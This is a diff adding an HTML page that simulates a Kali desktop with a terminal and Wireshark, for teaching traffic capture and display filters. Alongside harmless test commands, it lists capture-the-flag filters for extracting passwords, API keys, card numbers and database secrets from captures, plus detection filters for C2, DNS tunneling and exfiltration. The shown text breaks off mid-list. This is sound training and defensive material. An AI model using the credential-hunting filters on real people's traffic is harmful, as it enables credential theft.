@@ -1,0 +1,774 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Black Ice FilterDeck | Kali Lab</title>
+<style>
+:root{--ice:#7fe3ff;--ice2:#3aa8d8;--warn:#ffb454;--ok:#7dffb0;--kb:#3b82f6;--mono:"DejaVu Sans Mono",ui-monospace,"Cascadia Code",Consolas,Menlo,monospace;--sans:"Cantarell","Noto Sans","Segoe UI",system-ui,sans-serif}
+*{box-sizing:border-box;margin:0;padding:0}[hidden]{display:none!important}
+html,body{height:100%;overflow:hidden;background:#0b0f1e;color:#dfe8f2;font-family:var(--sans);font-size:14px}
+button{font:inherit;cursor:pointer}:focus-visible{outline:2px solid var(--kb);outline-offset:1px}
+.lab{display:flex;flex-direction:column;height:100%}
+/* top panel (XFCE style) */
+.panel{height:32px;flex:0 0 auto;display:flex;align-items:center;gap:.35rem;padding:0 .5rem;background:rgba(20,21,34,.97);border-bottom:1px solid #2b2e45;font-size:.8rem;position:relative;z-index:200}
+.panel .sp{flex:1}.panel .sep{width:1px;height:18px;background:#34374f;margin:0 .25rem}
+.kbtn,.ql{width:28px;height:26px;display:grid;place-items:center;border-radius:5px;border:1px solid transparent;background:transparent;color:#cfd6f5}.kbtn:hover,.ql:hover{background:#2a2d46;border-color:#3b3f60}.kbtn svg,.ql svg{width:18px;height:18px}
+.wsw{display:flex;gap:3px;margin:0 .3rem}.wsw i{width:20px;height:16px;border-radius:3px;border:1px solid #3b3f60;background:#1b1d2e}.wsw i.on{background:var(--kb);border-color:var(--kb)}
+.tasks{display:flex;gap:4px;min-width:0;overflow:hidden}.task{max-width:190px;padding:.18rem .7rem;border-radius:5px;border:1px solid #34374f;background:#1c1e31;color:#cfd6f5;font-size:.78rem;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}.task.on{background:#2c3158;border-color:var(--kb)}
+.tray{display:flex;align-items:center;gap:.6rem;color:#aab4dc}.tray svg{width:15px;height:15px}.panel a.back{color:#cfe3ff;text-decoration:none;border:1px solid #3b3f60;border-radius:5px;padding:.1rem .55rem;font-size:.75rem}.panel a.back:hover{border-color:var(--kb)}
+/* application menu */
+.kmenu{position:absolute;left:6px;top:33px;width:270px;background:rgba(24,25,40,.98);border:1px solid #34374f;border-radius:8px;padding:.3rem;box-shadow:0 14px 40px rgba(0,0,0,.6);z-index:300}
+.kmenu button{display:flex;gap:.6rem;align-items:center;width:100%;text-align:left;padding:.38rem .6rem;background:none;border:none;color:#dfe8f2;border-radius:5px;font-size:.82rem}.kmenu button:hover{background:var(--kb)}.kmenu button.dim{color:#8a92b5}.kmenu hr{border:none;border-top:1px solid #34374f;margin:.25rem 0}.kmenu b{color:var(--kb);width:1.2rem;text-align:center}
+/* desktop */
+.desk{position:relative;flex:1;min-height:0;overflow:hidden}
+.wall{position:absolute;inset:0;width:100%;height:100%}
+.dicon{position:absolute;left:18px;width:72px;text-align:center;font-size:.72rem;color:#e8ecff;text-shadow:0 1px 3px #000;cursor:default;padding:.2rem;border-radius:6px;border:1px solid transparent;background:transparent}.dicon:hover,.dicon:focus{background:rgba(59,130,246,.25);border-color:rgba(59,130,246,.5)}.dicon svg{width:44px;height:44px;display:block;margin:0 auto 2px}
+.ntf{position:absolute;right:14px;top:12px;z-index:150;background:rgba(24,25,40,.96);border:1px solid #34374f;border-left:3px solid var(--kb);padding:.5rem .8rem;border-radius:6px;font-size:.8rem;animation:winIn .3s}
+/* windows (Kali-Dark look) */
+.win{position:absolute;display:flex;flex-direction:column;min-width:320px;min-height:200px;border-radius:7px 7px 4px 4px;overflow:hidden;resize:both;border:1px solid #3a3d58;background:#1b1d2b;box-shadow:0 18px 50px rgba(0,0,0,.55)}
+.win.front{border-color:#4a5090;box-shadow:0 22px 60px rgba(0,0,0,.7)}.win.min{display:none}.win.max{left:0!important;top:0!important;width:100%!important;height:100%!important;resize:none;border-radius:0}
+.win.term{left:100px;top:10px;width:calc(50% - 112px);height:calc(100% - 20px)}.win.ws{left:50%;top:10px;width:calc(50% - 10px);height:calc(100% - 20px)}
+.win.open{animation:winIn .4s cubic-bezier(.2,.9,.3,1.2)}@keyframes winIn{from{opacity:0;transform:scale(.88) translateY(18px)}to{opacity:1;transform:none}}
+.tb{display:flex;align-items:center;gap:.5rem;padding:0 .3rem 0 .7rem;height:30px;flex:0 0 auto;background:linear-gradient(#2c2f45,#262838);font-size:.8rem;color:#c5cdf0;cursor:default;user-select:none;touch-action:none}
+.tb .tt{flex:1;text-align:center;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}.win:not(.front) .tb{color:#7c84a8}
+.wb{display:flex;gap:2px}.wb button{width:26px;height:22px;border-radius:4px;border:none;background:transparent;color:#c5cdf0;font-size:.8rem}.wb button:hover{background:#3a3e60}.wb button[data-a=x]:hover{background:#e5484d;color:#fff}
+.mbar{display:flex;gap:.9rem;padding:.2rem .7rem;background:#202235;border-bottom:1px solid #2b2e45;font-size:.76rem;color:#aab4dc;flex:0 0 auto;overflow:hidden;white-space:nowrap}
+.rec{width:9px;height:9px;border-radius:50%;background:#555;display:inline-block}.rec.on{background:#ff4d4d;animation:blink 1s infinite}@keyframes blink{50%{opacity:.25}}
+.strip{display:flex;gap:.35rem;align-items:center;overflow-x:auto;padding:.3rem .5rem;background:#181a29;border-bottom:1px solid #2b2e45;flex:0 0 auto}
+.strip .sl{font-size:.7rem;color:#8a92b5;flex:0 0 auto}.c2{flex:0 0 auto;font:11px var(--mono);padding:.15rem .5rem;border-radius:5px;border:1px solid #3b3f60;background:#1f2238;color:#cfe3ff}.c2:hover{border-color:var(--kb)}.c2.sm{color:var(--warn)}.c2.all{color:var(--ok);border-color:#2f6b52}
+.tout{flex:1;overflow:auto;padding:.6rem .8rem;font:13px/1.45 var(--mono);background:#0c0e18;color:#e0e6f0;cursor:text}
+.tl{white-space:pre-wrap;word-break:break-word}.ps1{color:#5aa2ff}.ps2{color:#e0e6f0}.err{color:#ff8a8a}.dim{color:#7f8fa9}.okc{color:#7dffb0}
+.tin .row2{display:flex;gap:.3rem}.tin input{flex:1;min-width:0;background:transparent;border:none;outline:none;color:#fff;font:inherit;caret-color:var(--ice)}
+.wsl{flex:1;display:flex;flex-direction:column;align-items:center;justify-content:center;gap:.8rem;background:#161827}.wsl h3{font-size:1.4rem}.wsl .pb{width:240px;height:6px;border-radius:6px;background:#2b2e45;overflow:hidden}.wsl .pb i{display:block;height:100%;width:0;background:var(--kb);animation:ld 1.2s linear forwards}@keyframes ld{to{width:100%}}
+.wsb{flex:1;display:flex;flex-direction:column;min-height:0;background:#161827}
+.wbar,.fbar{display:flex;gap:.4rem;align-items:center;padding:.3rem .5rem;background:#1b1d2e;border-bottom:1px solid #2b2e45;flex:0 0 auto;flex-wrap:wrap}
+.wbar button,.fbar button,.fol button{padding:.2rem .6rem;border-radius:5px;border:1px solid #3b3f60;background:#1f2238;color:#cfe3ff;font-size:.78rem}.wbar button:hover:not(:disabled),.fbar button:hover,.fol button:hover{border-color:var(--kb)}.wbar button:disabled{opacity:.4}
+.fbar input{flex:1;min-width:120px;padding:.3rem .5rem;border-radius:5px;border:2px solid #3b3f60;background:#0c0e18;color:#fff;font:12px var(--mono)}.fbar input.ok{border-color:#3ddc84}.fbar input.bad{border-color:#ff5c5c}
+.fbar select{max-width:150px;background:#1f2238;color:#cfe3ff;border:1px solid #3b3f60;border-radius:5px;padding:.2rem}
+.fmsg{font-size:.72rem;color:#ff9a9a;padding:0 .6rem;flex:0 0 auto}
+.wel{flex:1;overflow:auto;padding:1rem}.wel h4{margin-bottom:.6rem}.if{display:flex;align-items:center;gap:1rem;padding:.5rem .7rem;border:1px solid #2b2e45;border-radius:7px;margin-bottom:.4rem;cursor:pointer;background:#1b1d30}.if.on{border-color:var(--kb);background:#1d2a52}.if b{width:60px}.if span{flex:1;color:#8a92b5;font-size:.8rem}.if svg{width:110px;height:24px}
+.cap{flex:1;display:flex;flex-direction:column;min-height:0}.plist{flex:1;overflow:auto;min-height:80px;background:#12141f}
+.plist table{width:100%;border-collapse:collapse;font:11.5px var(--mono);table-layout:fixed}.plist th{position:sticky;top:0;background:#202235;text-align:left;padding:.2rem .4rem;color:#9fb0d8;z-index:1}.plist td{padding:.12rem .4rem;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;cursor:default}
+.plist th:nth-child(1){width:52px}.plist th:nth-child(2){width:78px}.plist th:nth-child(3),.plist th:nth-child(4){width:118px}.plist th:nth-child(5){width:70px}.plist th:nth-child(6){width:54px}
+.r-http td{background:rgba(125,255,176,.10)}.r-tcp td{background:rgba(182,156,255,.08)}.r-udp td{background:rgba(90,170,255,.12)}.r-tls td{background:rgba(190,120,255,.15)}.r-icmp td{background:rgba(255,130,190,.12)}.r-arp td{background:rgba(255,220,120,.12)}.r-app td{background:rgba(255,180,84,.11)}.r-smb td{background:rgba(120,220,220,.10)}
+tr.rst td{background:rgba(255,80,80,.22)!important;color:#ffb0b0}tr.sel td{background:#2a5d9f!important;color:#fff}tr.new td{animation:flash .9s}@keyframes flash{from{box-shadow:inset 0 0 0 99px rgba(127,227,255,.45)}}
+.pane{display:flex;height:34%;min-height:110px;border-top:1px solid #2b2e45;flex:0 0 auto}.det,.hexp{flex:1;overflow:auto;padding:.4rem .6rem;font:11.5px/1.5 var(--mono);min-width:0}.hexp{border-left:1px solid #2b2e45;margin:0;white-space:pre;color:#b9c6dc}
+.dh{color:#7fe3ff;margin-top:.2rem}.fr{color:#9fb0d8;padding-left:.8rem}.fv{cursor:pointer;color:#ffd58a;border-bottom:1px dotted #8a6d3b}.fv:hover{color:#fff}
+.wstat{padding:.2rem .6rem;background:#1b1d2e;border-top:1px solid #2b2e45;font-size:.72rem;color:#9fb0d8;flex:0 0 auto}
+.fol{position:absolute;left:6px;right:6px;top:36px;bottom:6px;z-index:5;display:flex;flex-direction:column;background:#161a2c;border:1px solid #4a5090;border-radius:8px;box-shadow:0 20px 60px rgba(0,0,0,.6)}
+.fol .fh{padding:.5rem .8rem;border-bottom:1px solid #2b2e45;font-size:.82rem}.fol .fh small{display:block;color:#8a92b5}.fol .bn{padding:.35rem .8rem;font-size:.78rem;background:#1a2342}.fol .bn div{margin:.1rem 0}
+.fol pre{flex:1;overflow:auto;margin:0;padding:.6rem .8rem;font:12px/1.45 var(--mono);white-space:pre-wrap;word-break:break-all}.fc{color:#ff9b9b;background:rgba(255,90,90,.08)}.fs{color:#8ec5ff;background:rgba(90,160,255,.08)}
+.fol .fb{display:flex;gap:.4rem;align-items:center;flex-wrap:wrap;padding:.4rem .8rem;border-top:1px solid #2b2e45;font-size:.78rem}.fol select{background:#1f2238;color:#cfe3ff;border:1px solid #3b3f60;border-radius:5px}
+.ctx{position:fixed;z-index:400;background:#1f2238;border:1px solid #4a5090;border-radius:8px;padding:.25rem;min-width:230px;box-shadow:0 10px 30px rgba(0,0,0,.5)}.ctx button{display:block;width:100%;text-align:left;background:none;border:none;color:#dfe8f2;padding:.35rem .6rem;border-radius:5px;font-size:.8rem}.ctx button:hover{background:var(--kb)}.ctx button:disabled{opacity:.4}
+.fly{position:fixed;left:0;top:0;width:10px;height:10px;border-radius:3px;pointer-events:none;z-index:350;background:#b69cff;color:#b69cff;box-shadow:0 0 12px currentColor}
+.fly.r-http{background:#7dffb0;color:#7dffb0}.fly.r-udp{background:#5aaaff;color:#5aaaff}.fly.r-tls{background:#be78ff;color:#be78ff}.fly.r-icmp{background:#ff82be;color:#ff82be}.fly.r-arp{background:#ffdc78;color:#ffdc78}.fly.r-app{background:#ffb454;color:#ffb454}.fly.r-smb{background:#78dcdc;color:#78dcdc}
+@media(max-width:860px){.dicon,.wsw{display:none}.win{left:0!important;top:0!important;width:100%!important;height:100%!important;resize:none;border-radius:0}.win:not(.front){display:none}.panel a.back{display:none}}
+@media(prefers-reduced-motion:reduce){.win.open,.rec.on,tr.new td,.wsl .pb i,.ntf{animation:none}.wsl .pb i{width:100%}}
+</style>
+</head>
+<body>
+<div id="lab" class="lab">
+  <div class="panel">
+    <button id="kmenu" class="kbtn" type="button" aria-label="Applications menu" title="Applications"><svg viewBox="0 0 24 24"><path d="M12 2 21 7v10l-9 5-9-5V7z" fill="#3b82f6"/><path d="M8 7v10M8 12l7-5M8 12l7 5" stroke="#0c0e18" stroke-width="2" stroke-linecap="round" fill="none"/></svg></button>
+    <span class="sep"></span>
+    <button id="qlT" class="ql" type="button" aria-label="Terminal Emulator" title="Terminal Emulator"><svg viewBox="0 0 24 24"><rect x="2" y="4" width="20" height="16" rx="3" fill="#0c0e18" stroke="#8a92b5"/><path d="m6 9 4 3-4 3M12 16h6" stroke="#7dffb0" stroke-width="2" fill="none" stroke-linecap="round"/></svg></button>
+    <button id="qlW" class="ql" type="button" aria-label="Wireshark" title="Wireshark"><svg viewBox="0 0 24 24"><rect x="2" y="3" width="20" height="18" rx="4" fill="#1f6fb2"/><path d="M5 18c2-1 3-5 4-9 1 4 2 7 5 8 2-1 3-4 4-8" stroke="#fff" stroke-width="2" fill="none" stroke-linecap="round"/></svg></button>
+    <span class="sep"></span>
+    <span class="wsw" aria-hidden="true"><i class="on"></i><i></i><i></i><i></i></span>
+    <div class="tasks" id="tasks"></div>
+    <span class="sp"></span>
+    <div class="tray"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><path d="M2 9a15 15 0 0 1 20 0M5 13a10 10 0 0 1 14 0M8.5 16.5a5 5 0 0 1 7 0"/><circle cx="12" cy="20" r="1" fill="currentColor"/></svg><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><path d="M3 9v6h4l5 4V5L7 9zM16 9a4 4 0 0 1 0 6"/></svg><span id="clk"></span><a class="back" href="index.html" title="Back to Black Ice FilterDeck">&larr; FilterDeck</a></div>
+  </div>
+  <div id="kmenuP" class="kmenu" hidden></div>
+  <div id="desk" class="desk">
+    <svg class="wall" viewBox="0 0 1600 900" preserveAspectRatio="xMidYMid slice" aria-hidden="true">
+      <defs><linearGradient id="wg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#0a0e1f"/><stop offset=".55" stop-color="#14183a"/><stop offset="1" stop-color="#0a2c4d"/></linearGradient>
+      <radialGradient id="wr" cx=".72" cy=".28" r=".6"><stop offset="0" stop-color="#5b4bf0" stop-opacity=".4"/><stop offset="1" stop-color="#5b4bf0" stop-opacity="0"/></radialGradient>
+      <radialGradient id="wb" cx=".15" cy=".95" r=".6"><stop offset="0" stop-color="#1e90ff" stop-opacity=".3"/><stop offset="1" stop-color="#1e90ff" stop-opacity="0"/></radialGradient></defs>
+      <rect width="1600" height="900" fill="url(#wg)"/><rect width="1600" height="900" fill="url(#wr)"/><rect width="1600" height="900" fill="url(#wb)"/>
+      <g fill="none" stroke="#5aa2ff" stroke-opacity=".14" stroke-width="1.5"><path d="M0 700 L520 380 L980 560 L1600 160"/><path d="M0 820 L640 480 L1100 700 L1600 360"/><path d="M200 900 L760 560 L1180 820"/><circle cx="1180" cy="300" r="260"/><circle cx="1180" cy="300" r="180" stroke-dasharray="6 10"/></g>
+      <g fill="#7c6cff" fill-opacity=".07"><path d="M520 380 L980 560 L760 560Z"/><path d="M980 560 L1600 160 L1600 360 L1100 700Z"/></g>
+      <text x="1560" y="860" text-anchor="end" font-family="sans-serif" font-size="58" font-weight="800" fill="#fff" fill-opacity=".05">BLACK ICE · FILTERDECK</text>
+    </svg>
+    <button class="dicon" style="top:14px" type="button"><svg viewBox="0 0 48 48"><path d="M4 12h14l4 5h22v25H4z" fill="#4a6fd8"/><path d="M4 20h40v22H4z" fill="#6b8cf0"/></svg>File System</button>
+    <button class="dicon" style="top:104px" type="button"><svg viewBox="0 0 48 48"><path d="M4 12h14l4 5h22v25H4z" fill="#4a6fd8"/><path d="M4 20h40v22H4z" fill="#6b8cf0"/><path d="M24 24l8 6h-3v8h-10v-8h-3z" fill="#fff"/></svg>Home</button>
+    <button class="dicon" style="top:194px" type="button"><svg viewBox="0 0 48 48"><path d="M12 14h24l-2 28H14z" fill="#8a92b5"/><path d="M9 10h30v4H9zM19 6h10v4H19z" fill="#aab4dc"/></svg>Trash</button>
+
+    <div class="win term open" id="wT">
+      <div class="tb"><span class="tt">kali@kali: ~</span><span class="wb"><button type="button" data-a="min" aria-label="Minimize">&#8211;</button><button type="button" data-a="max" aria-label="Maximize">&#9645;</button><button type="button" data-a="x" aria-label="Close">&#10005;</button></span></div>
+      <div class="mbar"><span>File</span><span>Edit</span><span>View</span><span>Terminal</span><span>Tabs</span><span>Help</span></div>
+      <div class="strip" id="chips"><span class="sl">Try it:</span></div>
+      <div class="strip" id="sims"><span class="sl">Threat sims:</span></div>
+      <div class="tout" id="tout"><div class="tin" id="tin"><div class="tl ps1" id="ps1">&#9484;&#9472;&#9472;(kali&#12927;kali)-[~]</div><div class="row2"><span class="ps2" id="ps2">&#9492;&#9472;$&nbsp;</span><input id="inp" spellcheck="false" autocomplete="off" aria-label="Terminal input"></div></div></div>
+    </div>
+
+    <div class="win ws" id="wW" hidden>
+      <div class="tb"><span class="rec" id="rec"></span><span class="tt" id="wtitle">The Wireshark Network Analyzer</span><span class="wb"><button type="button" data-a="min" aria-label="Minimize">&#8211;</button><button type="button" data-a="max" aria-label="Maximize">&#9645;</button><button type="button" data-a="x" id="wcl" aria-label="Close Wireshark">&#10005;</button></span></div>
+      <div class="mbar"><span>File</span><span>Edit</span><span>View</span><span>Go</span><span>Capture</span><span>Analyze</span><span>Statistics</span><span>Telephony</span><span>Wireless</span><span>Tools</span><span>Help</span></div>
+      <div class="wsl" id="wsl"><h3>Wireshark</h3><div class="pb"><i></i></div><small>Loading interfaces&hellip;</small></div>
+      <div class="wsb" id="wsb" hidden>
+        <div class="wbar"><button id="bS" type="button">&#9654; Start</button><button id="bP" type="button">&#9632; Stop</button><button id="bR" type="button">&#8635; Restart</button><button id="bF" type="button">Follow &#9656; TCP Stream</button></div>
+        <div class="fbar"><input id="flt" placeholder="Apply a display filter ... (press Enter)" spellcheck="false" aria-label="Display filter"><select id="fsel" aria-label="Filter library"></select><button id="fa" type="button">Apply</button><button id="fx" type="button" aria-label="Clear filter">&#10005;</button></div>
+        <div class="fmsg" id="fmsg"></div>
+        <div class="wel" id="wel"><h4>Capture &mdash; double-click an interface to start</h4><div id="ifs"></div><small style="color:#8a92b5">Tip: choose <b>any</b> to see everything, including loopback (127.0.0.1).</small></div>
+        <div class="cap" id="cap" hidden>
+          <div class="plist" id="plist"><table><thead><tr><th>No.</th><th>Time</th><th>Source</th><th>Destination</th><th>Protocol</th><th>Len</th><th>Info</th></tr></thead><tbody id="tb"></tbody></table></div>
+          <div class="pane"><div class="det" id="det">Select a packet. Click any amber value to filter on it.</div><pre class="hexp" id="hex"></pre></div>
+        </div>
+        <div class="wstat" id="stat">Ready to capture</div>
+      </div>
+      <div class="fol" id="fol" hidden>
+        <div class="fh"><b id="ftit"></b><small id="fmeta"></small></div><div class="bn" id="fban"></div><pre id="fbody"></pre>
+        <div class="fb"><button id="fpv" type="button">&#9664;</button><span id="fno"></span><button id="fnx" type="button">&#9654;</button><label>Show data as <select id="fmode"><option value="a">ASCII</option><option value="h">Hex Dump</option></select></label><button id="ffo" type="button">Filter Out This Stream</button><button id="fcl" type="button">Close</button></div>
+      </div>
+    </div>
+  </div>
+</div>
+<div id="ctx" class="ctx" hidden></div>
+
+<script>
+const G=[
+{id:"normal",name:"Normal network traffic flows",desc:"To observe a traffic flow, know how the protocol behaves, what triggers it, and the display filter that isolates it. Most web traffic is HTTPS, so raw HTTP, FTP and SMTP need test sites or local actions to capture clearly.",items:[
+{t:"HTTP and HTTP methods",b:"GET, POST, PUT, DELETE",how:"Most public sites enforce HTTPS, so test unencrypted HTTP with a developer test site such as httpbin.org. Browse to http://httpbin.org/get for GET, or run the curl commands below for the other methods.",
+ cmds:[["HTTP GET","curl http://httpbin.org/get"],["HTTP POST","curl -X POST http://httpbin.org/post -d \"test=hello\""],["HTTP PUT","curl -X PUT http://httpbin.org/put -d \"update=data\""],["DELETE","curl -X DELETE http://httpbin.org/delete"]],
+ f:[["All HTTP traffic","http"],["HTTP GET","http.request.method == \"GET\""],["HTTP POST","http.request.method == \"POST\""],["HTTP PUT","http.request.method == \"PUT\""],["HTTP DELETE","http.request.method == \"DELETE\""]]},
+{t:"HTTPS",b:"Encrypted web traffic",how:"Visit any modern website over SSL/TLS, such as https://www.google.com or https://example.com. Wireshark shows the TLS handshake and encrypted application data, but you cannot read the plaintext without the server's private key or session keys.",
+ f:[["TLS traffic","tls"],["SSL (older name)","ssl"],["By port 443","tcp.port == 443"]]},
+{t:"WebSocket",b:"Live two-way connections",how:"Open a WebSocket echo service or test page such as https://www.websocket.org/echo.html, or connect to a public WebSocket API endpoint like a cryptocurrency ticker feed.",
+ cmds:[["Example endpoint","wss://stream.binance.com:9443/ws/btcusdt@trade"]],
+ f:[["WebSocket traffic","websocket"],["HTTP upgrade handshake","http.upgrade == \"websocket\""]]},
+{t:"TCP",b:"Transmission Control Protocol",how:"TCP carries almost all standard web browsing (HTTP/HTTPS). Loading any webpage generates large amounts of TCP traffic, including connection handshakes (SYN, SYN-ACK, ACK) and teardowns (FIN).",
+ f:[["All TCP traffic","tcp"],["Connection setup only","tcp.flags.syn == 1 and tcp.flags.ack == 0"]]},
+{t:"UDP",b:"User Datagram Protocol",how:"UDP is connectionless and used for streaming, gaming and DNS lookups. Run a domain lookup to trigger it instantly (a DNS query over UDP port 53), or start a video call or stream a video.",
+ cmds:[["DNS lookup","nslookup google.com"]],
+ f:[["All UDP traffic","udp"],["DNS traffic (UDP port 53)","dns"]]},
+{t:"SMTP",b:"Simple Mail Transfer Protocol",how:"Webmail (Gmail, Outlook web) uses HTTPS, not raw SMTP. To capture real SMTP, send mail from a desktop client such as Thunderbird or Outlook, use a local test mail server container, or test with Telnet. Use the single copy button to copy the whole session. In a real terminal, run the first line, then type the remaining lines one at a time after the server greets you, pressing Enter after each. The Kali Lab can also run the whole block for you.",
+ cmds:[["Terminal session","telnet gmail-smtp-in.l.google.com 25\nHELO gmail.com\nMAIL FROM:<test@example.com>\nRCPT TO:<recipient@example.com>\nDATA\nHello World\n.\nQUIT"]],
+ f:[["SMTP traffic","smtp"],["Standard SMTP","tcp.port == 25"],["Submission","tcp.port == 587"]]},
+{t:"FTP",b:"File Transfer Protocol",how:"Most browsers no longer support FTP. Use a client such as FileZilla, or the command line, to connect to a public test FTP server such as test.rebex.net or ftp.dlptest.com.",
+ cmds:[["Command line FTP","ftp test.rebex.net"]],
+ f:[["Control channel and commands","ftp"],["File transfer data channel","ftp-data"],["By port 21","tcp.port == 21"]]},
+{t:"ICMP",b:"Internet Control Message Protocol",how:"Open a command prompt or terminal and use the ping utility.",
+ cmds:[["Windows","ping 8.8.8.8"],["Mac / Linux","ping -c 4 8.8.8.8"]],f:[["ICMP traffic","icmp"]]},
+{t:"IGMP",b:"Internet Group Management Protocol",how:"Routers and local devices use IGMP to manage multicast group memberships (IPTV, local streaming, smart home discovery). It runs automatically in the background on local networks. To force a refresh, restart your network adapter or router, or join a multicast stream on your local network.",
+ f:[["IGMP traffic","igmp"]]},
+{t:"ARP",b:"Address Resolution Protocol",how:"ARP resolves IP addresses to MAC addresses on your local subnet and triggers whenever your computer talks to another device on the same network. To force it, clear your local ARP cache, then ping your gateway IP.",
+ cmds:[["Ping the gateway","ping 192.168.1.1"]],f:[["ARP traffic","arp"]]}
+]},
+{id:"states",name:"TCP connection states",desc:"Trigger the core TCP states with simple terminal or browser actions: the 3-way handshake, a reset, and a graceful close.",items:[
+{t:"3-way handshake",b:"SYN, SYN-ACK, ACK",how:"Every time your computer opens a TCP connection to a server (loading a webpage, or connecting to a port), it performs this handshake. Open any website, or use curl or telnet.",
+ cmds:[["Trigger","curl http://example.com"]],
+ f:[["Entire handshake sequence","tcp.flags.syn == 1 || (tcp.flags.ack == 1 && tcp.flags.syn == 0)"],["SYN (client starts)","tcp.flags.syn == 1 and tcp.flags.ack == 0"],["SYN-ACK (server replies)","tcp.flags.syn == 1 and tcp.flags.ack == 1"],["ACK (client confirms)","tcp.flags.ack == 1 and tcp.len == 0"]]},
+{t:"RST (Reset)",b:"Abrupt teardown",how:"A Reset tears down a connection instantly, without a graceful close. It happens when a port is closed, a connection times out, or a firewall drops a packet. Connect to a local port where nothing is listening and the host replies with RST.",
+ cmds:[["Netcat","nc 127.0.0.1 9999"],["curl","curl http://127.0.0.1:9999"]],f:[["Reset packets","tcp.flags.reset == 1"]]},
+{t:"FIN (Finish)",b:"Graceful close",how:"A FIN starts an orderly close once data transfer is complete. Request a server that closes right after responding (HTTP/1.0, or the Connection: close header). After the response, the client or server sends FIN to signal it has no more data.",
+ cmds:[["Trigger","curl -H \"Connection: close\" http://httpbin.org/get"]],f:[["FIN packets","tcp.flags.fin == 1"]]}
+]},
+{id:"common",name:"Common Wireshark filters",desc:"Everyday filters for addresses, ports, protocols and conversations. Replace each {placeholder} with a real value before you apply the filter.",items:[
+{t:"Addresses and conversations",b:"IP, MAC, source and destination",how:"Use these to follow one host, one device or one conversation between two hosts.",
+ f:[["IP address","ip.addr == {ip_address}","Shows all packets involving the IP address, both to and from it."],
+    ["Source and destination","ip.src == {ip_address A} && ip.dst == {ip_address B}","Shows packets from address A to address B, useful for tracking communication between two devices."],
+    ["MAC address","eth.addr == {mac_address}","Shows all packets that involve the Ethernet (MAC) address."],
+    ["Conversation","(ip.addr == {ip_address A} && ip.addr == {ip_address B}) && (tcp.port == {port_number})","Shows all traffic between the two IP addresses over one TCP port, commonly used for HTTPS traffic."]]},
+{t:"Ports, protocols and exclusion",b:"Narrow down or remove noise",how:"Pick a port or protocol to focus on, or exclude a protocol you do not need.",
+ f:[["TCP port","tcp.port == {port_number}","Shows all TCP packets where the source or destination port matches."],
+    ["Protocol (HTTP)","http","Shows all HTTP packets. Very useful for analyzing unencrypted traffic."],
+    ["Exclude (no ARP)","!arp","Shows every packet except ARP, to focus on higher-level protocols without ARP noise."]]},
+{t:"Flags, DNS queries and size",b:"Connection setup, lookups, large packets",how:"Spot connection attempts, client DNS lookups and unusually large frames.",
+ f:[["TCP SYN flag","tcp.flags.syn == 1 && tcp.flags.ack == 0","Shows TCP SYN packets that start a connection, useful for analyzing connection setups."],
+    ["DNS queries","dns.flags.response == 0","Shows DNS query packets only, excluding responses, so you see the lookups clients send."],
+    ["Length or size","frame.len > 1000","Shows packets with a frame length above 1000 bytes, useful for spotting larger packets."]]}
+]},
+{id:"ctf",name:"CTF filters",desc:"Capture-the-flag hunting: find credentials and secrets inside a packet capture.",items:[
+{t:"Web logins",b:"Form logins, failures and the successful login",how:"Apply the filter, then right-click a matching packet and choose Follow > TCP Stream to read the full exchange.",
+ f:[["HTTP form logins","http.request.method == \"POST\" && http.request.uri contains \"login\"","Then: follow each stream to see username=…&password=…"],
+    ["Failed attempts","http.response.code == 401","Then: these are the server replies, so select one and Follow its stream to see the password that was tried."],
+    ["The successful login","http.request.method == \"POST\" && http.request.uri contains \"login\" && http.response.code != 401","Then: this will not isolate it. Find the stream among the 7 POSTs whose reply is 200, using the stream indexes from the 401 filter. Its Follow banner also shows the issued session cookie."]]},
+{t:"Secrets in HTTP",b:"Basic auth, API keys, JSON and config leaks",how:"Filter on the URI, then Follow the stream to see what the request or response exposed.",
+ f:[["HTTP Basic auth","http.request.uri contains \"payroll\"","Then: Follow shows the Authorization: Basic … header, and the banner decodes it."],
+    ["API key in a URL","http.request.uri contains \"api_key\"","Then: the key is visible right in the request line."],
+    ["Card numbers in a JSON response","http.request.uri contains \"/api/v1/export\"","Then: the JSON is in the server reply of the same stream, so Follow shows the card numbers."],
+    ["Leaked config / database password","http.request.uri contains \"config\"","Then: Follow shows DB_PASS=… in the response."]]},
+{t:"FTP and SMTP credentials",b:"Cleartext mail and file transfer logins",how:"Both protocols can expose credentials in cleartext or Base64. Follow the stream to read them.",
+ f:[["FTP USER/PASS","ftp.request.command == \"USER\" || ftp.request.command == \"PASS\"","Then: Follow shows both in one stream."],
+    ["SMTP AUTH PLAIN","smtp.req.command == \"AUTH\"","Then: the banner decodes the Base64 credentials."],
+    ["SMTP email body with a password","smtp.req.command == \"Subject\" || smtp.req.command == \"Employee\"","Then: these are the Subject line and the body line holding the password."]]}
+]},
+{id:"hunt",name:"Attack hunting filters",desc:"42 filters for spotting attacker behavior: tunneling, scanning, lateral movement, C2 beacons and exfiltration. Source: @bbck2basics, Cybersecurity Simplified. Each filter is a lead to investigate, not proof of an attack.",items:[
+{t:"DNS recon and tunneling",b:"8 filters",how:"DNS is a favorite channel for recon, C2 staging and tunneling.",
+ f:[["#1 DNS ANY query","dns.qry.type == 255","Recon for zone transfer"],
+    ["#2 NXDOMAIN flood","dns.flags.response == 0 && dns.count.answers == 0","DGA domains failing"],
+    ["#3 DNS to pastebin","dns.qry.name contains \"pastebin\"","C2 staging"],
+    ["#4 Random subdomains","dns.qry.name matches \"\\\\.[a-z0-9]{30,}\\\\.\"","DGA pattern"],
+    ["#5 Oversized DNS","udp.port == 53 && dns.qry.name.len > 50","Tunneling variant"],
+    ["#6 Non-standard DNS","dns && ip.addr != 8.8.8.8 && ip.addr != 1.1.1.1","Rogue DNS server"],
+    ["#35 Fake Microsoft","dns.qry.name contains \"microsoft\" && !(ip.addr == 13.0.0.0/8)","Typosquat C2"],
+    ["#42 AAAA tunneling","dns.qry.type == 28","IPv6 DNS tunnel"]]},
+{t:"HTTP, web shells and beacons",b:"12 filters",how:"Look for automated tools, tunnels, web shells, large uploads and regular check-ins.",
+ f:[["#7 Python scripts","http.user_agent contains \"python\"","Automated tools"],
